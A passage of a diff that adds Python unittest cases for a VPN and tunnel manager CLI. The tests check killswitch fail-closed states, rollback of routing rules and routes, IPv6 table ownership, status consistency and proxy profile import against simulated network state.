+        self.assertIn("ip daddr 10.55.0.0/24 accept", nft_txt)
+        self.assertIn("dport { 53, 853 } drop", nft_txt)
+        self.assertIn('oifname { "wlan*", "wlx*", "lan*", "eth*", "en*", "ppp*", "wwan*" } drop', nft_txt)
+
+        # Repeated recovery/watcher/reconcile/activation attempts under persistent conflict stay fail-closed!
+        self.assertEqual(self.run_cli("_portal-grace-watch", extra_env=conflict_env).returncode, 0)
+        self.assertEqual(self.run_cli("_reconcile", extra_env=conflict_env).returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge", extra_env=conflict_env).stdout.strip(), "KILL")
+        r_retry = self.run_cli("up", "--scene", "shield", "--profile", "r2-p03-wg", extra_env=conflict_env)
+        self.assertNotEqual(r_retry.returncode, 0)
+        self.assertEqual(json.loads((self.run_dir / "state.json").read_text())["status"], "killswitch-hold")
+        self.assertIn('oifname { "wlan*", "wlx*", "lan*", "eth*", "en*", "ppp*", "wwan*" } drop', (self.run_dir / "nftables.conf").read_text())
+        self.assertEqual(self.run_cli("down").returncode, 0)
+
+        # ── Case B: DNS /etc/resolv.conf write failure at expiration ──
+        if os.geteuid() != 0:
+            ro_dir = self.base / "ro-etc"
+            ro_dir.mkdir()
+            ro_resolv = ro_dir / "resolv.conf"
+            ro_resolv.write_text("nameserver 192.168.1.1\n", encoding="utf-8")
+            dns_env = {"CZ_TUNNEL_RESOLV_CONF": str(ro_resolv)}
+            try:
+                self.assertEqual(
+                    self.run_cli(
+                        "up",
+                        "--scene",
+                        "shield",
+                        "--profile",
+                        "r2-p03-wg",
+                        "--dns",
+                        "portal-grace=120",
+                        "--storage",
+                        "persistent",
+                        extra_env=dns_env,
+                    ).returncode,
+                    0,
+                )
+                st_d = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+                st_d["portal_grace_until"] = int(time.time()) - 1
+                (self.run_dir / "state.json").write_text(json.dumps(st_d), encoding="utf-8")
+
+                # Make directory read-only so atomic_write(ro_resolv) fails with PermissionError
+                ro_dir.chmod(0o555)
+                r_watch_dns = self.run_cli("_portal-grace-watch", extra_env=dns_env)
+                self.assertEqual(r_watch_dns.returncode, 0, r_watch_dns.stderr)
+                st_dns_fail = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+                self.assertFalse(st_dns_fail["active"])
+                self.assertEqual(st_dns_fail["status"], "killswitch-hold")
+                self.assertEqual(st_dns_fail["badge"], "KILL")
+                nft_dns_fail = (self.run_dir / "nftables.conf").read_text(encoding="utf-8")
+                self.assertIn('oifname { "lo", "usb0" } accept', nft_dns_fail)
+                self.assertIn("dport { 53, 853 } drop", nft_dns_fail)
+                self.assertIn('oifname { "wlan*", "wlx*", "lan*", "eth*", "en*", "ppp*", "wwan*" } drop', nft_dns_fail)
+            finally:
+                ro_dir.chmod(0o755)
+                self.run_cli("down", extra_env=dns_env)
+
+        # ── Case C: Detached watcher subprocess expiring into conflict does NOT self-SIGTERM ──
+        net_state_c = self.base / "fake_net_p03_spawn.json"
+        net_state_c.write_text(
+            json.dumps(
+                {
+                    "ifaces": {
+                        "lo": {"addrs": ["127.0.0.1/8"], "up": True},
+                        "wlan0": {"addrs": ["192.168.1.50/24"], "up": True},
+                        "usb0": {"addrs": ["10.55.0.1/24"], "up": True},
+                    },
+                    "rules": {"-4": [], "-6": []},
+                    "routes": {"-4": {"main": {}}, "-6": {"main": {}}},
+                    "nft_table": None,
+                    "ip_forward": "0",
+                }
+            ),
+            encoding="utf-8",
+        )
+        spawn_env = {
+            "CZ_TUNNEL_FAKE_SPAWN_WATCHER": "1",
+            "CZ_TUNNEL_FAKE_NET_STATE": str(net_state_c),
+            "CZ_TUNNEL_PORTAL_POLL_INTERVAL": "0.05",
+            "CZ_TUNNEL_PORTAL_MIN_WAIT": "999",
+        }
+        try:
+            self.assertEqual(
+                self.run_cli(
+                    "up",
+                    "--scene",
+                    "shield",
+                    "--profile",
+                    "r2-p03-wg",
+                    "--dns",
+                    "portal-grace=120",
+                    "--storage",
+                    "ephemeral",
+                    extra_env=spawn_env,
+                ).returncode,
+                0,
+            )
+            # Inject foreign priority 155 rule while detached watcher is running and expire deadline
+            ns_data = json.loads(net_state_c.read_text(encoding="utf-8"))
+            ns_data["rules"]["-4"].append({"priority": 155, "spec": "from all lookup 250"})
+            net_state_c.write_text(json.dumps(ns_data), encoding="utf-8")
+            st_c = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+            st_c["portal_grace_until"] = int(time.time()) - 1
+            (self.run_dir / "state.json").write_text(json.dumps(st_c), encoding="utf-8")
+
+            # Wait purely for detached watcher (zero CLI status/_reconcile polling)
+            deadline = time.monotonic() + 2.5
+            while time.monotonic() < deadline:
+                cur_c = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+                if cur_c.get("status") == "killswitch-hold":
+                    break
+                time.sleep(0.05)
+            st_c_after = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+            self.assertFalse(st_c_after["active"])
+            self.assertEqual(st_c_after["status"], "killswitch-hold")
+            self.assertEqual(st_c_after["badge"], "KILL")
+            self.assertFalse((self.run_dir / ".fake-portal-watcher.pid").exists())
+        finally:
+            self.run_cli("down", extra_env=spawn_env)
+
+    def test_r2_p1_4_incremental_routing_rollback_at_every_operation_boundary(self) -> None:
+        net_state_file = self.base / "fake_net_state_p14.json"
+        initial_net = {
+            "ifaces": {
+                "lo": {"addrs": ["127.0.0.1/8"], "up": True},
+                "wlan0": {"addrs": ["192.168.1.50/24"], "up": True},
+                "usb0": {"addrs": ["10.55.0.1/24"], "up": True},
+            },
+            "rules": {
+                "-4": [
+                    {"priority": 0, "spec": "from all lookup local"},
+                    {"priority": 32766, "spec": "from all lookup main"},
+                ],
+                "-6": [
+                    {"priority": 0, "spec": "from all lookup local"},
+                    {"priority": 32766, "spec": "from all lookup main"},
+                ],
+            },
+            "routes": {
+                "-4": {
+                    "main": {"default": ["default", "via", "192.168.1.1", "dev", "wlan0"]},
+                    "155": {"198.51.100.0/24": ["198.51.100.0/24", "dev", "wlan0"]},
+                },
+                "-6": {"main": {}},
+            },
+            "nft_table": None,
+            "ip_forward": "0",
+        }
+        net_state_file.write_text(json.dumps(initial_net, indent=2) + "\n", encoding="utf-8")
+        extra = {"CZ_TUNNEL_FAKE_NET_STATE": str(net_state_file)}
+
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "p14-wg-a",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(endpoint="203.0.113.10:51820"),
+            extra_env=extra,
+        )
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "p14-wg-b",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(endpoint="203.0.113.20:51820"),
+            extra_env=extra,
+        )
+
+        fail_boundaries = [
+            "route replace default dev wg0 table 155",
+            "rule add priority 150",
+            "rule add priority 152",
+            "rule add priority 153",
+            "rule add priority 155",
+            "nft -f",
+        ]
+
+        # 1. From OFF: failure at every operation boundary leaves network state identical to initial_net!
+        for boundary in fail_boundaries:
+            r_fail = self.run_cli(
+                "up",
+                "--scene",
+                "shield",
+                "--profile",
+                "p14-wg-a",
+                "--lan-bypass",
+                "on",
+                "--storage",
+                "ephemeral",
+                extra_env={**extra, "CZ_TUNNEL_FAKE_NET_FAIL_MATCH": boundary},
+            )
+            self.assertNotEqual(r_fail.returncode, 0, f"Expected failure at {boundary}")
+            after_off = json.loads(net_state_file.read_text(encoding="utf-8"))
+            self.assertEqual(after_off, initial_net, f"Leaked resources after failure from OFF at {boundary}")
+            self.assertFalse((self.run_dir / "state.json").exists())
+
+        # 2. Replacing an active session (`sidekick` C-TUN over usb0 -> `shield` failing at each boundary):
+        #    every partial wg0/rule/route acquisition is unwound and `sidekick` C-TUN snapshot is restored verbatim!
+        r_base = self.run_cli(
+            "up",
+            "--scene",
+            "sidekick",
+            "--scope",
+            "global-tun",
+            "--engine",
+            "hev",
+            "--upstream",
+            "socks5://10.55.0.2:1080",
+            "--storage",
+            "ephemeral",
+            extra_env=extra,
+        )
+        self.assertEqual(r_base.returncode, 0, r_base.stderr)
+        active_snap = json.loads(net_state_file.read_text(encoding="utf-8"))
+
+        for boundary in fail_boundaries:
+            (self.run_dir / ".fake_net_failed_once").unlink(missing_ok=True)
+            r_rep_fail = self.run_cli(
+                "up",
+                "--scene",
+                "shield",
+                "--profile",
+                "p14-wg-b",
+                "--lan-bypass",
+                "on",
+                "--storage",
+                "ephemeral",
+                extra_env={
+                    **extra,
+                    "CZ_TUNNEL_FAKE_NET_FAIL_MATCH": boundary,
+                    "CZ_TUNNEL_FAKE_NET_FAIL_ONCE": "1",
+                },
+            )
+            self.assertNotEqual(r_rep_fail.returncode, 0, f"Expected replacement failure at {boundary}")
+            after_rep = json.loads(net_state_file.read_text(encoding="utf-8"))
+            self.assertEqual(after_rep, active_snap, f"Replacement rollback drifted at boundary {boundary}")
+            st_cur = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+            self.assertTrue(st_cur["active"])
+            self.assertEqual(st_cur["scene"], "sidekick")
+            self.assertEqual(st_cur["badge"], "TUN")
+
+        self.assertEqual(self.run_cli("down", extra_env=extra).returncode, 0)
+        self.assertEqual(json.loads(net_state_file.read_text(encoding="utf-8")), initial_net)
+
+    def test_r2_p1_5_complete_ipv4_ipv6_rule_route_and_table_ownership(self) -> None:
+        net_state_file = self.base / "fake_net_state_p15.json"
+        seeded_net = {
+            "ifaces": {
+                "lo": {"addrs": ["127.0.0.1/8"], "up": True},
+                "wlan0": {"addrs": ["192.168.1.50/24"], "up": True},
+                "lan0": {"addrs": ["192.168.10.5/24"], "up": True},
+                "usb0": {"addrs": ["10.55.0.1/24"], "up": True},
+            },
+            "rules": {
+                "-4": [
+                    {"priority": 0, "spec": "from all lookup local"},
+                    {"priority": 200, "spec": "fwmark 0x99 lookup 200"},
+                    {"priority": 32766, "spec": "from all lookup main"},
+                ],
+                "-6": [
+                    {"priority": 0, "spec": "from all lookup local"},
+                    {"priority": 200, "spec": "fwmark 0x99 lookup 200"},
+                    {"priority": 32766, "spec": "from all lookup main"},
+                ],
+            },
+            "routes": {
+                "-4": {
+                    "main": {
+                        "default": ["default", "via", "192.168.1.1", "dev", "wlan0"],
+                        "10.55.0.2/32": ["10.55.0.2/32", "via", "10.55.0.254", "dev", "usb0"],
+                        "10.200.0.0/24": ["10.200.0.0/24", "via", "192.168.10.1", "dev", "lan0"],
+                    },
+                    "155": {
+                        "198.51.100.0/24": ["198.51.100.0/24", "via", "192.168.1.254", "dev", "wlan0"],
+                    },
+                },
+                "-6": {"main": {}},
+            },
+            "nft_table": None,
+            "ip_forward": "0",
+        }
+        net_state_file.write_text(json.dumps(seeded_net, indent=2) + "\n", encoding="utf-8")
+        ip_fwd_file = self.base / "p15_ip_forward"
+        ip_fwd_file.write_text("0\n", encoding="utf-8")
+        (self.sys_net / "lan0").mkdir(exist_ok=True)
+        extra = {
+            "CZ_TUNNEL_FAKE_NET_STATE": str(net_state_file),
+            "CZ_TUNNEL_PROC_IP_FORWARD": str(ip_fwd_file),
+        }
+
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "p15-wg",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(allowed_ips="10.200.0.0/24"),
+            extra_env=extra,
+        )
+
+        # 1. Occupied IPv6 rule priority 155 MUST be rejected without mutating network state!
+        r_v6_conflict = self.run_cli(
+            "up",
+            "--scene",
+            "shield",
+            "--profile",
+            "p15-wg",
+            "--storage",
+            "ephemeral",
+            extra_env={**extra, "CZ_TUNNEL_FOREIGN_RULE_PRIOS_V6": "155"},
+        )
+        self.assertNotEqual(r_v6_conflict.returncode, 0)
+        self.assertIn("IPv6 routing rule priorities", r_v6_conflict.stderr)
+        self.assertEqual(json.loads(net_state_file.read_text(encoding="utf-8")), seeded_net)
+
+        # 2. Unowned `default` route in table 155 MUST be rejected without overwriting table 155!
+        with_foreign_155_default = json.loads(json.dumps(seeded_net))
+        with_foreign_155_default["routes"]["-4"]["155"]["default"] = ["default", "dev", "wlan0"]
+        net_state_file.write_text(json.dumps(with_foreign_155_default, indent=2) + "\n", encoding="utf-8")
+        r_tbl_conflict = self.run_cli(
+            "up",
+            "--scene",
+            "shield",
+            "--profile",
+            "p15-wg",
+            "--storage",
+            "ephemeral",
+            extra_env=extra,
+        )
+        self.assertNotEqual(r_tbl_conflict.returncode, 0)
+        self.assertIn("table 155", r_tbl_conflict.stderr)
+        self.assertEqual(json.loads(net_state_file.read_text(encoding="utf-8")), with_foreign_155_default)
+        net_state_file.write_text(json.dumps(seeded_net, indent=2) + "\n", encoding="utf-8")
+
+        # 3. Unsuccessful IPv6 additions (`ip -6` failing with check=False) MUST NOT record fake ownership!
+        (self.run_dir / ".net_ops.jsonl").unlink(missing_ok=True)
+        r_v6_unavail = self.run_cli(
+            "up",
+            "--scene",
+            "shield",
+            "--profile",
+            "p15-wg",
+            "--storage",
+            "ephemeral",
+            extra_env={**extra, "CZ_TUNNEL_FAKE_NET_FAIL_MATCH": "/usr/sbin/ip -6"},
+        )
+        self.assertEqual(r_v6_unavail.returncode, 0, r_v6_unavail.stderr)
+        st_no_v6 = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+        self.assertEqual(st_no_v6["owned"]["rule_prios_v6"], [])
+        self.assertEqual(st_no_v6["owned"]["route_tables_v6"], [])
+        self.assertEqual(self.run_cli("down", extra_env=extra).returncode, 0)
+        ops_no_v6 = [" ".join(a) for a in self._read_net_ops()]
+        self.assertFalse(any("ip -6 rule del" in c or "route flush" in c for c in ops_no_v6), ops_no_v6)
+        self.assertEqual(json.loads(net_state_file.read_text(encoding="utf-8")), seeded_net)
+
+        # 4. Pre-existing `10.55.0.2/32` route in `main` and unrelated `198.51.100.0/24` in table 155
+        #    are preserved across activation, portal-grace refresh, expiration, and teardown!
+        self.assertEqual(
+            self.run_cli(
+                "up",
+                "--scene",
+                "sidekick",
+                "--scope",
+                "global-tun",
+                "--engine",
+                "hev",
+                "--upstream",
+                "socks5://10.55.0.2:1080",
+                "--killswitch",
+                "strict",
+                "--storage",
+                "ephemeral",
+                extra_env=extra,
+            ).returncode,
+            0,
+        )
+        during_tun = json.loads(net_state_file.read_text(encoding="utf-8"))
+        self.assertEqual(during_tun["routes"]["-4"]["main"]["10.55.0.2/32"], ["10.55.0.2/32", "dev", "usb0"])
+        self.assertEqual(
+            during_tun["routes"]["-4"]["155"]["198.51.100.0/24"],
+            ["198.51.100.0/24", "via", "192.168.1.254", "dev", "wlan0"],
+        )
+        self.assertEqual(self.run_cli("portal-grace", "--seconds", "30", extra_env=extra).returncode, 0)
+        st_pg = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+        st_pg["portal_grace_until"] = int(time.time()) - 1
+        (self.run_dir / "state.json").write_text(json.dumps(st_pg), encoding="utf-8")
+        self.assertEqual(self.run_cli("_portal-grace-watch", extra_env=extra).returncode, 0)
+        self.assertEqual(self.run_cli("down", extra_env=extra).returncode, 0)
+        self.assertEqual(json.loads(net_state_file.read_text(encoding="utf-8")), seeded_net)
+
+        # 5. Pre-existing `10.200.0.0/24` route in `main` overwritten by `dropbox` is restored verbatim on `down`!
+        self.assertEqual(
+            self.run_cli("up", "--scene", "dropbox", "--profile", "p15-wg", "--storage", "ephemeral", extra_env=extra).returncode,
+            0,
+        )
+        self.assertEqual(
+            json.loads(net_state_file.read_text(encoding="utf-8"))["routes"]["-4"]["main"]["10.200.0.0/24"],
+            ["10.200.0.0/24", "dev", "wg0"],
+        )
+        self.assertEqual(self.run_cli("down", extra_env=extra).returncode, 0)
+        self.assertEqual(json.loads(net_state_file.read_text(encoding="utf-8")), seeded_net)
+
+    def test_r2_p1_6_unprivileged_vs_privileged_status_persisted_state_and_hud_parity(self) -> None:
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "p16-wg",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(),
+        )
+        self.assertEqual(
+            self.run_cli("up", "--scene", "shield", "--profile", "p16-wg", "--storage", "ephemeral").returncode,
+            0,
+        )
+
+        def read_all_four_surfaces(unpriv_extra: dict[str, str]) -> tuple[dict[str, Any], dict[str, Any], dict[str, Any], str]:
+            r_unpriv = self.run_cli("status", "--json", extra_env=unpriv_extra)
+            self.assertEqual(r_unpriv.returncode, 0, r_unpriv.stderr)
+            unpriv_st = json.loads(r_unpriv.stdout)
+            r_unpriv_badge = self.run_cli("status", "--badge", extra_env=unpriv_extra)
+            self.assertEqual(r_unpriv_badge.stdout.strip(), unpriv_st["badge"])
+
+            r_priv = self.run_cli("status", "--json", extra_env={k: v for k, v in unpriv_extra.items() if k in ("CZ_TUNNEL_FAKE_MISSING_IFACES",)})
+            self.assertEqual(r_priv.returncode, 0, r_priv.stderr)
+            priv_st = json.loads(r_priv.stdout)
+
+            persisted = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+            # HUD (`czctl` read_live_state) reads `badge` directly from persisted state.json
+            hud_badge = str(persisted.get("badge") or "")
+            return unpriv_st, priv_st, persisted, hud_badge
+
+        # 1. Healthy operation + Permission denial (`nft` and `wg` returning EPERM as user `kali`):
+        #    MUST report WG (never a false KILL!), matching privileged CLI, state.json, and HUD!
+        perm_denied_env = {
+            "CZ_TUNNEL_SIMULATE_UNPRIVILEGED": "1",
+            "CZ_TUNNEL_FAKE_PERM_DENIED": "nft,wg",
+            "CZ_TUNNEL_NO_SUDO_RECONCILE": "1",
+        }
+        unpriv_ok, priv_ok, persisted_ok, hud_ok = read_all_four_surfaces(perm_denied_env)
+        self.assertEqual(unpriv_ok["status"], "up")
+        self.assertEqual(unpriv_ok["badge"], "WG")
+        self.assertEqual(priv_ok["badge"], "WG")
+        self.assertEqual(persisted_ok["badge"], "WG")
+        self.assertEqual(hud_ok, "WG")
+
+        # 2. Confirmed worker/interface loss WITHOUT privileged hold establishment (`sudo -n` unavailable):
+        #    unprivileged status MUST NOT report KILL before a hold is actually established!
+        unpriv_loss_no_sudo = {
+            "CZ_TUNNEL_SIMULATE_UNPRIVILEGED": "1",
+            "CZ_TUNNEL_FAKE_PERM_DENIED": "nft,wg",
+            "CZ_TUNNEL_FAKE_MISSING_IFACES": "wg0",
+            "CZ_TUNNEL_NO_SUDO_RECONCILE": "1",
+        }
+        r_unpriv_no_hold = self.run_cli("status", "--json", extra_env=unpriv_loss_no_sudo)
+        self.assertEqual(r_unpriv_no_hold.returncode, 0)
+        st_no_hold = json.loads(r_unpriv_no_hold.stdout)
+        self.assertNotEqual(st_no_hold["status"], "killswitch-hold")
+        self.assertNotEqual(st_no_hold["badge"], "KILL")
+        self.assertEqual(st_no_hold["status"], "degraded")
+        self.assertEqual(st_no_hold["badge"], "ERR")
+
+        # 3. Confirmed worker/interface loss WITH privileged `_reconcile` helper (`czctl-helpers` sudoers grant):
+        #    hold IS established in nftables.conf + state.json, and ALL FOUR surfaces agree on KILL!
+        unpriv_loss_with_reconcile = {
+            "CZ_TUNNEL_SIMULATE_UNPRIVILEGED": "1",
+            "CZ_TUNNEL_FAKE_PERM_DENIED": "nft,wg",
+            "CZ_TUNNEL_FAKE_MISSING_IFACES": "wg0",
+            "CZ_TUNNEL_ALLOW_SANDBOX_PRIV_RECONCILE": "1",
+        }
+        unpriv_k, priv_k, persisted_k, hud_k = read_all_four_surfaces(unpriv_loss_with_reconcile)
+        self.assertEqual(unpriv_k["status"], "killswitch-hold")
+        self.assertEqual(unpriv_k["badge"], "KILL")
+        self.assertEqual(priv_k["status"], "killswitch-hold")
+        self.assertEqual(priv_k["badge"], "KILL")
+        self.assertEqual(persisted_k["status"], "killswitch-hold")
+        self.assertEqual(persisted_k["badge"], "KILL")
+        self.assertEqual(hud_k, "KILL")
+        self.assertIn("dport { 53, 853 } drop", (self.run_dir / "nftables.conf").read_text(encoding="utf-8"))
+
+    def test_r2_p1_7_strict_replacement_and_rollback_with_hostname_vpn_profiles(self) -> None:
+        dns_file = self.base / "fake_dns_p17.json"
+        dns_file.write_text(
+            json.dumps(
+                {
+                    "online": True,
+                    "block_under_killswitch_hold": True,
+                    "hosts": {
+                        "wg1.vpn.example": "198.51.100.11",
+                        "wg2.vpn.example": "198.51.100.22",
+                        "socks.vpn.example": "198.51.100.33",
+                    },
+                    "queries": [],
+                }
+            ),
+            encoding="utf-8",
+        )
+        dns_env = {"CZ_TUNNEL_FAKE_DNS_FILE": str(dns_file)}
+
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "wg-host-1",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(endpoint="wg1.vpn.example:51820"),
+            extra_env=dns_env,
+        )
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "wg-host-2",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(endpoint="wg2.vpn.example:51820"),
+            extra_env=dns_env,
+        )
+
+        # 1. Initial bring-up resolves wg1.vpn.example and writes numeric Endpoint into workers/wg0.conf
+        r_up1 = self.run_cli("up", "--scene", "shield", "--profile", "wg-host-1", "--storage", "ephemeral", extra_env=dns_env)
+        self.assertEqual(r_up1.returncode, 0, r_up1.stderr)
+        self.assertIn("Endpoint = 198.51.100.11:51820", (self.run_dir / "workers" / "wg0.conf").read_text(encoding="utf-8"))
+
+        # 2. Strict replacement `wg-host-1 -> wg-host-2`: DNS goes offline as soon as teardown_locked holds killswitch,
+        #    yet preflight cache + numeric Endpoint rewrite completes activation with strict protection continuously active!
+        (self.run_dir / ".net_ops.jsonl").unlink(missing_ok=True)
+        r_up2 = self.run_cli("up", "--scene", "shield", "--profile", "wg-host-2", "--storage", "ephemeral", extra_env=dns_env)
+        self.assertEqual(r_up2.returncode, 0, r_up2.stderr)
+        self.assertIn("Endpoint = 198.51.100.22:51820", (self.run_dir / "workers" / "wg0.conf").read_text(encoding="utf-8"))
+        ops_rep = [" ".join(a) for a in self._read_net_ops()]
+        self.assertFalse(any("nft delete table inet cz_tunnel" in c for c in ops_rep), "Strict protection dropped during replacement!")
+
+        # 3. Failed replacement `wg-host-2 -> socks.vpn.example` (worker start failure AFTER strict hold installed):
+        #    rollback restores `wg-host-2` even when external DNS is completely offline (`online=False` after preflight)!
+        r_fail_rep = self.run_cli(
+            "up",
+            "--scene",
+            "shield",
+            "--engine",
+            "hev",
+            "--upstream",
+            "socks5://socks.vpn.example:1080",
+            "--storage",
+            "ephemeral",
+            extra_env={**dns_env, "CZ_TUNNEL_FAKE_FAIL_UNITS": "cz-tunnel-hev@shield.service"},
+        )
+        self.assertNotEqual(r_fail_rep.returncode, 0)
+        st_rb = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+        self.assertTrue(st_rb["active"])
+        self.assertEqual(st_rb["profile"], "wg-host-2")
+        self.assertEqual(st_rb["badge"], "WG")
+        self.assertIn("Endpoint = 198.51.100.22:51820", (self.run_dir / "workers" / "wg0.conf").read_text(encoding="utf-8"))
+
+        dns_log = json.loads(dns_file.read_text(encoding="utf-8"))
+        self.assertTrue(all(q["ok"] for q in dns_log["queries"]), f"Unexpected post-teardown DNS lookup under hold: {dns_log['queries']}")
+
+    def test_r2_p2_8_http_proxy_import_and_cross_scene_reuse(self) -> None:
+        # 1. Import via stdin, uri, and file across USB HTTP, non-USB HTTP, authenticated HTTPS, and SOCKS5
+        r_usb = self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "usb-http",
+            "--storage",
+            "ephemeral",
+            stdin_text="http://10.55.0.2:8080\n",
+        )
+        self.assertEqual(r_usb.returncode, 0, r_usb.stderr)
+
+        r_lan_http = self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "lan-http",
+            "--storage",
+            "ephemeral",
+            "--json",
+            stdin_text="http://192.0.2.20:8080\n",
+        )
+        self.assertEqual(r_lan_http.returncode, 0, r_lan_http.stderr)
+        lan_meta = json.loads(r_lan_http.stdout)
+        self.assertEqual(lan_meta["scene"], "surgical")
+        self.assertEqual(lan_meta["engine"], "none")
+
+        uri_file = self.base / "https-proxy.uri"
+        uri_file.write_text("https://bob:s3cr3t@198.51.100.88:8443\n", encoding="utf-8")
+        r_https = self.run_cli("import", "--from", "file", str(uri_file), "--name", "corp-https", "--storage", "persistent")
+        self.assertEqual(r_https.returncode, 0, r_https.stderr)
+
+        r_s5 = self.run_cli("import", "--from", "uri", "socks5://192.0.2.20:1080", "--name", "lan-s5", "--storage", "ephemeral")
+        self.assertEqual(r_s5.returncode, 0, r_s5.stderr)
+
+        # 2. Listing redacts credentials and preserves compatible defaults; strict schema still rejects invalid combos
+        r_list = self.run_cli("list-profiles", "--json")
+        self.assertEqual(r_list.returncode, 0, r_list.stderr)
+        self.assertNotIn("s3cr3t", r_list.stdout)
+        listed = {item["name"]: item for item in json.loads(r_list.stdout)}
+        self.assertEqual(set(listed.keys()), {"usb-http", "lan-http", "corp-https", "lan-s5"})
+        self.assertEqual(listed["usb-http"]["scene"], "sidekick")
+        self.assertEqual(listed["lan-http"]["scene"], "surgical")
+        self.assertEqual(listed["lan-s5"]["scene"], "shield")
+
+        bad_json = json.dumps({"schema": 1, "name": "bad-rs", "engine": "redsocks", "scene": "shield", "upstream": "http://192.0.2.20:8080"})
+        r_bad = self.run_cli("import", "--from", "stdin", "--name", "bad-rs", stdin_text=bad_json)
+        self.assertNotEqual(r_bad.returncode, 0)
+
+        # 3. Reusable selection of imported non-USB HTTP profile across default (surgical), sidekick, and iot-tap
+        self.assertEqual(self.run_cli("up", "--profile", "lan-http").returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge").stdout.strip(), "PX")
+        self.assertIn("http 192.0.2.20 8080", (self.run_dir / "proxychains.conf").read_text(encoding="utf-8"))
+
+        self.assertEqual(self.run_cli("up", "--scene", "sidekick", "--profile", "lan-http").returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge").stdout.strip(), "HPRX")
+        self.assertIn('export HTTP_PROXY="http://192.0.2.20:8080"', (self.run_dir / "proxy.env").read_text(encoding="utf-8"))
+
+        (self.sys_net / "lan0").mkdir(exist_ok=True)
+        self.assertEqual(self.run_cli("up", "--scene", "iot-tap", "--profile", "lan-http").returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge").stdout.strip(), "TAP")
+        rs_conf = (self.run_dir / "workers" / "redsocks-iot-tap.conf").read_text(encoding="utf-8")
+        self.assertIn("type = http-connect;", rs_conf)
+        self.assertIn("ip = 192.0.2.20;", rs_conf)
+        self.assertEqual(self.run_cli("down").returncode, 0)
+
+
+class patch_env:
+    def __init__(self, new_env: dict[str, str]) -> None:
+        self._new = new_env
+        self._old: dict[str, str] = {}
+
+    def __enter__(self) -> None:
+        self._old = dict(os.environ)
+        os.environ.clear()
+        os.environ.update(self._new)
+
+    def __exit__(self, exc_type, exc, tb) -> None:
+        os.environ.clear()
+        os.environ.update(self._old)
+
+
+if __name__ == "__main__":
+    unittest.main()
